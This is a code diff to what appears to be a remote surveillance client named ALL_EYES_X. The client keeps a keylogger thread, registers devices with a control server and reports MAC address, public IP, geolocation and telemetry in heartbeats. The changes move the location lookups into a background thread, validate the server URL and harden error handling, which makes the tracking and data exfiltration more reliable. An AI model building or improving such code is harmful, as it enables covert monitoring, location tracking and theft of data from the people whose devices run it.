@@ -692,7 +692,7 @@ def get_os_language():
 
 
 # ============================================================
-def get_system_info():
+def get_system_info(include_network_location=True):
     caps = capability_profile()
     info = {
         'device_id': DEVICE_ID,
@@ -716,19 +716,20 @@ def get_system_info():
         'ram_total': get_ram_total_gb(),
         'architecture': platform.machine(),
         'mac': get_mac_address(),
-        'public_ip': get_public_ip(),
+        'public_ip': get_public_ip() if include_network_location else '',
         'country': 'Unknown',
         'city': 'Unknown',
         'latitude': 0.0,
         'longitude': 0.0,
         'capabilities': caps,
     }
-    try:
-        loc = get_geo_location()
-        if loc:
-            info.update(loc)
-    except:
-        pass
+    if include_network_location:
+        try:
+            loc = get_geo_location()
+            if loc:
+                info.update(loc)
+        except Exception:
+            pass
     return info
 
 
@@ -2549,8 +2550,15 @@ def _http_json(endpoint, data=None, method='POST', channel='control'):
     traffic retries once; bulk frames do not, because a stale frame is worthless
     by the time a retry would land.
     """
-    parsed = urlparse(SERVER_URL)
-    path = (parsed.path or '') + endpoint
+    try:
+        parsed = urlparse(SERVER_URL)
+        # Accessing port also validates invalid or out-of-range ports.
+        _ = parsed.port
+        if parsed.scheme not in ('http', 'https') or not parsed.hostname or parsed.username or parsed.password or parsed.query or parsed.fragment:
+            raise ValueError('use an http(s) URL with a host and optional port/path, without credentials, query or fragment')
+    except ValueError as exc:
+        return {'error': f'Invalid server URL: {exc}'}
+    path = (parsed.path or '').rstrip('/') + '/' + endpoint.lstrip('/')
     body = None
     headers = {
         'User-Agent': 'ALL_EYES_X-Client/3.5',
@@ -2571,9 +2579,16 @@ def _http_json(endpoint, data=None, method='POST', channel='control'):
             if not raw:
                 return {'error': f'HTTP {status}', 'status': status}
             try:
-                return json.loads(raw.decode('utf-8', 'replace'))
-            except json.JSONDecodeError:
-                return {'error': 'Invalid JSON response', 'status': status}
+                result = json.loads(raw.decode('utf-8', 'replace'))
+            except (json.JSONDecodeError, UnicodeError):
+                return {'error': f'HTTP {status}: response was not JSON; verify the server URL and proxy route', 'status': status}
+            if not isinstance(result, dict):
+                return {'error': f'HTTP {status}: expected a JSON object from the server', 'status': status}
+            if status >= 400:
+                detail = result.get('error') or result.get('message') or 'request failed'
+                result['error'] = f'HTTP {status}: {detail}'
+                result['status'] = status
+            return result
         except (http.client.HTTPException, ConnectionError, OSError, TimeoutError) as e:
             last_error = e
             _close_conn(channel)
@@ -3285,9 +3300,31 @@ class ALLEYESXClient:
         self.last_hardware_report_time = 0
         self.keylogger_thread = None
         self.touch_event_id = 0
+        self._network_location = None
+        self._network_location_thread = None
+
+    def _collect_network_location(self):
+        # Optional internet lookups must never block the first registration.
+        try:
+            info = {}
+            public_ip = get_public_ip()
+            if public_ip and public_ip != '0.0.0.0':
+                info['public_ip'] = public_ip
+            info.update(get_geo_location() or {})
+            self._network_location = info
+        except Exception as exc:
+            print(f'[-] Optional network location lookup failed: {exc}')
+            self._network_location = {}
 
     def register(self):
-        sys_info = get_system_info()
+        print('[*] Collecting local system information before registration...', flush=True)
+        sys_info = get_system_info(include_network_location=False)
+        if self._network_location is not None:
+            sys_info.update(self._network_location)
+        if self._network_location_thread is None:
+            self._network_location_thread = threading.Thread(target=self._collect_network_location, daemon=True)
+            self._network_location_thread.start()
+        print(f'[*] Connecting to {SERVER_URL}...', flush=True)
         attempt = 0
         while True:
             attempt += 1
@@ -3312,6 +3349,7 @@ class ALLEYESXClient:
                 
                 hw_result = api_request(f'/api/device/{self.device_id}/hardware', inventory)
                 if hw_result.get('success'):
+                    self.last_hardware_report_time = time.time()
                     print("[+] Hardware inventory submitted successfully")
                 else:
                     print(f"[-] Hardware submission result: {hw_result}")
@@ -3349,6 +3387,8 @@ class ALLEYESXClient:
                         or platform.node() or socket.gethostname(),
         }
         payload.update(collect_security_telemetry())
+        if self._network_location:
+            payload.update(self._network_location)
 
         result = api_request('/api/heartbeat', payload)
 
